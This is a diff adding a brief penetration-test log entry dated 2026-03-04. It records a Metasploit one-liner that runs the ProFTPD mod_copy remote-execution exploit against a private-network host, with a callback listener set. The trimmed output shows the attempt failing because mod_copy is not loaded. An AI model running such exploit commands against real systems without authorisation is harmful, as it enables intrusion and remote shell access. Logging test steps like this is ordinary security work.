@@ -1,0 +1,12 @@
+# ProFTPD mod_copy exploitation attempt (2026-03-04 06:05)
+Command:
+```
+msfconsole -q -x "use exploit/unix/ftp/proftpd_modcopy_exec; set RHOSTS 192.168.100.227; set RPORT 80; set RPORT_FTP 2121; set SITEPATH /var/www; set TARGETURI /; set TMPPATH /tmp; set LHOST 10.0.0.1; set LPORT 6668; run; exit -y"
+```
+Output (trimmed):
+```
+[*] 192.168.100.227:80 - 192.168.100.227:2121 - Connected to FTP server
+[*] 192.168.100.227:80 - 192.168.100.227:2121 - Sending copy commands to FTP server
+[-] 192.168.100.227:80 - Exploit aborted due to failure: unknown: 192.168.100.227:2121 - Failure copying from /proc/self/cmdline
+```
+Observation: server returns 500 on `SITE CPFR/CPTO`, indicating mod_copy is not loaded.
